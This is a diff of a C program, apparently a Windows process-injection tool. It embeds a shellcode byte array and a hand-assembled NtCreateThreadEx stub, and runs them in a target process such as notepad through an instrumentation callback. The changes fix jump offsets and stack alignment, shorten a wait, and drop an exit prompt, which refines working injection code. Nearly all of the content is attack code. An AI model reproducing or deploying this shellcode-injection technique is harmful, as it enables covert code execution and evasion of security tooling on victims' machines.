@@ -36,17 +36,17 @@ unsigned char buf[] = {
 	0x05, 0xc9, 0xde, 0x81, 0xff, 0xd5, 0x48, 0x83, 0xc4, 0x28, 0x3c, 0x06, 0x7c, 0x0a,
 	0x80, 0xfb, 0xe0, 0x75, 0x05, 0xbb, 0x5d, 0x2b, 0x47, 0xf5, 0x6a, 0x00, 0x59, 0x41,
 	0x89, 0xda, 0xff, 0xd5
-};
+}; 
 
-// unsigned char buf[] = {0xC3};
+//unsigned char buf[] = {0xEB, 0xFE};
 // compile the asm to obj file 
 unsigned char asm_NtcreateThreadEx[] = {
 	0x48, 0xBA, 0x11, 0x11, 0x11, 0x11, 0x11, 0x11, 0x11, 0x11, // mov rdx, 11...
-	0x80, 0x3A, 0x00,                                           // cmp byte [rdx], 0
+	0x80, 0x3A, 0x00,                                           // cmp byte ptr [rdx], 0
 	0x74, 0x02,                                                 // je Execute_payload
-	0xEB, 0x64,                                                 // jmp restore_Execution
+	0xEB, 0x62,                                                 // jmp restore_Execution
 	// Execute_payload:
-	0xC6, 0x02, 0x01,                                           // mov byte [rdx], 1
+	0xC6, 0x02, 0x01,                                           // mov byte ptr [rdx], 1
 	0x9C,                                                       // pushfq
 	0x50,                                                       // push rax
 	0x51,                                                       // push rcx
@@ -60,7 +60,6 @@ unsigned char asm_NtcreateThreadEx[] = {
 	0xBA, 0xFF, 0xFF, 0x1F, 0x00,                               // mov edx, 1FFFFFh
 	0x4D, 0x33, 0xC0,                                           // xor r8, r8
 	0x49, 0xC7, 0xC1, 0xFF, 0xFF, 0xFF, 0xFF,                   // mov r9, -1
-	0x6A, 0x00,                                                 // push 0 (Dummy/Alignment)
 	0x6A, 0x00,                                                 // push 0 (Arg 11)
 	0x6A, 0x00,                                                 // push 0 (Arg 10)
 	0x6A, 0x00,                                                 // push 0 (Arg 9)
@@ -69,10 +68,10 @@ unsigned char asm_NtcreateThreadEx[] = {
 	0x6A, 0x00,                                                 // push 0 (Arg 6)
 	0x48, 0xB8, 0x22, 0x22, 0x22, 0x22, 0x22, 0x22, 0x22, 0x22, // mov rax, 22...
 	0x50,                                                       // push rax (Arg 5)
-	0x48, 0x83, 0xEC, 0x28,                                     // sub rsp, 28h
+	0x48, 0x83, 0xEC, 0x20,                                     // sub rsp, 20h
 	0x48, 0xB8, 0x33, 0x33, 0x33, 0x33, 0x33, 0x33, 0x33, 0x33, // mov rax, 33...
 	0xFF, 0xD0,                                                 // call rax
-	0x48, 0x83, 0xC4, 0x68,                                     // add rsp, 68h
+	0x48, 0x83, 0xC4, 0x58,                                     // add rsp, 58h
 	0x41, 0x5B,                                                 // pop r11
 	0x41, 0x5A,                                                 // pop r10
 	0x41, 0x59,                                                 // pop r9
@@ -170,7 +169,7 @@ BOOL InstrumentationCallback(HANDLE hProcess) {
 	printf("[+] Callback Registered successfully \n");
 	printf("[#] Press <Enter> to run insteuemntation callback ...");
 	
-	Sleep(10000); // wait for notepad or idk ur target proc to make syscall
+	Sleep(5000); // wait for notepad or idk ur target proc to make syscall
 
 	CloseHandle(hProcess);
 	return TRUE;
@@ -250,8 +249,6 @@ int wmain(int argc, wchar_t* argv[]) {
 	}
 
 
-	printf("[*] Press <Enter> to exist...");
-	(void)getchar();
 	// unregistered 
 	HMODULE hNtdll = GetModuleHandleW(L"ntdll.dll");
 	pfNtSetInformationProcess NtSetInformationProcess = (pfNtSetInformationProcess)GetProcAddress(hNtdll, "NtSetInformationProcess");
